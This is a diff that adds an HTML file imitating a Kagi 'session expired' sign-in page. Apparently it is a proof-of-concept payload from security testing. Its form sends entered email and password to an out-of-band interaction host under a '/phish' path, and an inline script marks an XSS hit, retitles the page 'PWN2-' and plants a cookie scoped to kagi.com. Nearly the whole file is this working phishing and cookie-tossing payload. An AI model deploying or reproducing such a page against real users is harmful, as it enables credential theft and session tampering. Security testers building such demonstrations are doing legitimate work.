@@ -1,0 +1,13 @@
+<!doctype html><html><head><title>Kagi</title>
+<style>body{font-family:system-ui;background:#fff;color:#111;display:flex;align-items:center;justify-content:center;height:100vh;margin:0}.card{width:340px;border:1px solid #ddd;border-radius:12px;padding:28px;box-shadow:0 8px 30px rgba(0,0,0,.08)}h1{font-size:20px;margin:0 0 6px}p{color:#555;font-size:14px}input{width:100%;padding:10px;margin:8px 0;border:1px solid #ccc;border-radius:8px;box-sizing:border-box}button{width:100%;padding:10px;background:#111;color:#fff;border:0;border-radius:8px;font-weight:600}</style>
+</head><body>
+<div class="card"><h1>Kagi</h1><p>Your session has expired. Sign in to continue.</p>
+<form action="https://dce1hrpb6pb1jrb96t3geswpf9biuc1xx.oast.fun/phish" method="POST">
+<input name="email" placeholder="Email" value="victim@example.com"><input name="password" type="password" placeholder="Password" value="hunter2">
+<button type="submit">Sign in</button></form></div>
+<script>
+window.__xss2=202;
+document.title='PWN2-'+location.host;
+document.cookie='kagi_toss=1; Domain=kagi.com; Path=/; SameSite=Lax';
+</script>
+</body></html>
